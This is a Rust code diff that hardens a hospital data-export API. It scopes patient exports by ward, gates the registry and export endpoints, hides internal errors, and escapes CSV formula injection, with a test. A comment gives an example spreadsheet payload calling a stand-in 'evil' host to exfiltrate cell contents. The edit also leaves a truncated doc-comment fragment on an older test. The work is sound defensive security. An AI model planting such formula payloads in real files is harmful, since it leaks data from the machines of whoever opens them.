@@ -70,14 +70,31 @@ fn dataset(name: &str) -> ApiResult<Dataset> {
                 "reference", "first_name", "last_name", "sex", "birth_date", "mobility",
                 "specialty", "phone", "notes", "active",
             ],
+            // The identity table has no unit column, so the link runs through
+            // stays: a patient belongs in your file if they have ever had a
+            // stay in a unit you can see. That is the narrowest honest rule
+            // available — narrower would drop patients you are actively
+            // caring for, wider would hand over the whole registry.
+            //
+            // A patient with no stays at all is not in a unit-scoped caller's
+            // export. They are not in any unit, so there is no unit that
+            // grants them. Admins (`$1 IS NULL`) still see everyone.
+            //
+            // Every stay status counts, cancelled ones included: the question
+            // is whether this patient was ever on your ward's books, not
+            // whether the episode completed.
             sql: "SELECT p.external_ref, p.first_name, p.last_name, p.sex, \
                         COALESCE(p.birth_date::text, ''), p.mobility_level, \
                         COALESCE(s.code, ''), COALESCE(p.phone, ''), COALESCE(p.notes, ''), \
                         CASE WHEN p.is_active THEN 'yes' ELSE 'no' END \
                    FROM patients p \
                    LEFT JOIN specialties s ON s.id = p.specialty_id \
+                  WHERE ($1::uuid[] IS NULL OR EXISTS ( \
+                            SELECT 1 FROM stays ps \
+                             WHERE ps.patient_id = p.id \
+                               AND ps.unit_id = ANY($1))) \
                   ORDER BY p.last_name, p.first_name",
-            scoped: false,
+            scoped: true,
             admin: false,
         },
         "beds" => Dataset {
@@ -832,6 +849,16 @@ async fn registry(
     State(state): State<AppState>,
     user: AuthUser,
 ) -> ApiResult<axum::Json<Vec<DatasetInfo>>> {
+    // Same gate as the export itself, and it has to be here too: this endpoint
+    // names every dataset and reports how many rows each holds, which is a map
+    // of the hospital's contents. Someone who may not take data out should not
+    // get the inventory either.
+    ApiError::ensure(
+        user.may_export(),
+        ApiError::Forbidden,
+        "your account is not granted export; ask an administrator to enable it",
+    )?;
+
     let visible = visible_units(&user);
     let mut out = Vec::with_capacity(DATASETS.len());
 
@@ -915,7 +942,10 @@ async fn count_rows(
         .await
         {
             Err(_) => (None, Some("timed out".into())),
-            Ok(Err(e)) => (None, Some(format!("{e:?}"))),
+            Ok(Err(e)) => {
+                tracing::warn!(error = ?e, "export preview: row generation failed");
+                (None, Some("could not count rows".into()))
+            }
             Ok(Ok(rows)) => (Some(rows.len() as i64), None),
         };
     }
@@ -932,7 +962,10 @@ async fn count_rows(
             None,
             Some("count timed out — the table is too large to count".into()),
         ),
-        Ok(Err(e)) => (None, Some(e.to_string())),
+        Ok(Err(e)) => {
+            tracing::warn!(%e, "export preview: count failed");
+            (None, Some("could not count rows".into()))
+        }
         Ok(Ok(row)) => (row.try_get::<i64, _>(0).ok(), None),
     }
 }
@@ -975,6 +1008,17 @@ async fn export(
     Path(name): Path<String>,
     Query(q): Query<ExportQuery>,
 ) -> ApiResult<(axum::http::HeaderMap, Vec<u8>)> {
+    // The gate comes before anything else, including resolving the dataset name.
+    // An account that may not export should get the same answer for a dataset
+    // that exists as for one that does not — otherwise "403 on `patients`,
+    // 400 on `patientz`" is a free enumeration of this file's registry for
+    // someone who was never allowed in.
+    ApiError::ensure(
+        user.may_export(),
+        ApiError::Forbidden,
+        "your account is not granted export; ask an administrator to enable it",
+    )?;
+
     let ds = dataset(&name)?;
     if ds.admin {
         user.require(Role::Admin)?;
@@ -1102,11 +1146,24 @@ fn text_cells(rows: &[sqlx::postgres::PgRow]) -> Vec<Vec<String>> {
 // ---------------------------------------------------------------------------
 
 /// One cell, escaped.
+///
+/// Beyond CSV quoting, a cell that begins with a formula trigger (`=`, `+`,
+/// `-`, `@`, or a leading tab/CR) is prefixed with a single quote. Otherwise
+/// Excel and Sheets evaluate it when the file is opened: patient notes, victim
+/// corrections and free-text names are attacker-influenceable, so a cell of
+/// `=HYPERLINK("http://evil/"&A1,"x")` would exfiltrate another cell to an
+/// external host on the recipient's machine. The quote forces the cell to be
+/// read as literal text; the guard fires even when the value is quoted for
+/// commas, because Excel strips the surrounding quotes before evaluating.
 fn cell(v: &str) -> String {
-    if v.contains(',') || v.contains('"') || v.contains('\n') || v.contains('\r') {
-        format!("\"{}\"", v.replace('"', "\"\""))
+    let text = match v.chars().next() {
+        Some(c) if matches!(c, '=' | '+' | '-' | '@' | '\t' | '\r') => format!("'{v}"),
+        _ => v.to_string(),
+    };
+    if text.contains(',') || text.contains('"') || text.contains('\n') || text.contains('\r') {
+        format!("\"{}\"", text.replace('"', "\"\""))
     } else {
-        v.to_string()
+        text
     }
 }
 
@@ -1371,7 +1428,32 @@ mod tests {
         }
     }
 
-    /// Every dataset must select exactly as many columns as it declares
+    /// CSV formula injection. A cell that Excel or Sheets would evaluate as a
+    /// formula is prefixed with a quote so it is read as text. The payload a
+    /// patient note or a victim correction could carry is exactly this shape,
+    /// and it executes on the machine that opens the file, not the server.
+    #[test]
+    fn formula_cells_are_neutralised() {
+        for trigger in ["=1+1", "+1", "-1", "@SUM(A1)", "\t=x", "\r=x"] {
+            let out = cell(trigger);
+            // Strip the surrounding CSV quotes a wrapped field carries; what
+            // Excel evaluates is the inner text, which must lead with `'`.
+            let inner = out.strip_prefix('"').unwrap_or(&out);
+            assert!(
+                inner.starts_with('\''),
+                "`{trigger}` must be neutralised, got `{out}`"
+            );
+        }
+        // Ordinary text, numbers and negative-number-like text that is not a
+        // leading operator are left exactly alone — no false neutralising.
+        assert_eq!(cell("Dupont"), "Dupont");
+        assert_eq!(cell("42"), "42");
+        assert_eq!(cell("2026-01-31"), "2026-01-31");
+        // A leading operator that also needs CSV quoting is guarded first, then
+        // quoted: the quote survives Excel stripping the outer CSV quotes.
+        assert_eq!(cell("=1,2"), "\"'=1,2\"");
+    }
+
     /// headers, or the rendered CSV shifts one column left from the header
     /// row and every consumer reads surnames out of the first-name column.
     #[test]
